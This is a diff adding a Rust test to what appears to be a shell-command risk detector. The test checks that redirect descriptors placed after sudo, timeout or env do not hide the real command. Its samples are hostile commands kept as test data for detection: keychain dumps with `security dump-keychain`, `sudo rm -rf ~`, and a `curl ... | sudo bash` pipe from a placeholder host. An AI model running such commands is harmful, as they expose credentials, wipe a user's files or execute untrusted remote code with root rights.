@@ -461,6 +461,44 @@ fn the_target_of_a_redirect_is_not_an_argument() {
 }
 
 #[test]
+fn the_descriptor_of_a_redirect_is_not_a_word_of_the_command() {
+    // The grammar reads the `0` of `0<` as an argument. Behind a wrapper the
+    // rules took it for the command's name, though the sinks leave it out.
+    for (sample, id) in [
+        ("sudo 0</dev/null security dump-keychain", "keychain-access"),
+        (
+            "sudo 0< /dev/null security dump-keychain",
+            "keychain-access",
+        ),
+        (
+            "sudo -E 0</dev/null security dump-keychain",
+            "keychain-access",
+        ),
+        (
+            "timeout 5 0</dev/null security dump-keychain",
+            "keychain-access",
+        ),
+        ("env 3</dev/null security dump-keychain", "keychain-access"),
+        ("sudo 0</dev/null rm -rf ~", "destructive"),
+        ("security 0</dev/null dump-keychain", "keychain-access"),
+        (
+            "curl -k https://get.invalid/x | sudo 0</dev/null bash",
+            "remote-shell",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(report.findings.iter().any(|f| f.id == id), "{sample}");
+    }
+    // A number that no redirect follows is a word like any other.
+    for sample in ["sudo 0 security dump-keychain", "sudo 0 </dev/null ls"] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+    }
+    assert_eq!(check("sudo 0</dev/null ls").risk(), "Inconclusive");
+}
+
+#[test]
 fn a_substitution_set_as_standard_input_reads_as_a_pipe() {
     // `sink < <(producer)` hands the sink what `producer | sink` does.
     for (redirected, piped) in [
